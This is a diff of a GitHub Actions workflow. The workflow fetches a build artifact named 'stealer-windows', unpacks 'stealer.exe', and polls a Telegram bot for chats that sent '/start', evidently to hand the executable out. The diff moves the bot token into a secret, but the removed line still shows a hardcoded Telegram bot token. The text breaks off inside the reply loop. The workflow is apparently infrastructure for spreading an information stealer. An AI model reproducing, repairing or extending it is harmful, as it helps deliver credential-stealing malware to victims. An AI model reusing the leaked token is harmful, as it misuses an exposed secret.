@@ -1,3 +1,4 @@
+# YAML · .github/workflows/bot.yml · GitHub Actions (ubuntu-latest) · bot artifact relay
 name: bot-poll
 
 on:
@@ -15,17 +16,17 @@ jobs:
     steps:
       - name: fetch exe and reply
         env:
-          BOT: "9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
+          BOT: ${{ secrets.BOT_TOKEN }}
           REPO: "${{ github.repository }}"
           GH_TOKEN: "${{ github.token }}"
         run: |
           URL=$(curl -s -H "Authorization: Bearer $GH_TOKEN" \
             "https://api.github.com/repos/$REPO/actions/artifacts?name=stealer-windows" \
             | jq -r '.artifacts[0].archive_download_url')
+          [ "$URL" = "null" ] && { echo "no artifact"; exit 1; }
           curl -sL -H "Authorization: Bearer $GH_TOKEN" -o /tmp/a.zip "$URL"
           unzip -o /tmp/a.zip -d /tmp/
           chmod +x /tmp/stealer.exe
-          ls -la /tmp/stealer.exe
 
           UPDATES=$(curl -s "https://api.telegram.org/bot$BOT/getUpdates")
           echo "$UPDATES" | jq -r '.result[] | select(.message.text != null) | select(.message.text | startswith("/start")) | .message.chat.id' | sort -u | while read CHAT; do
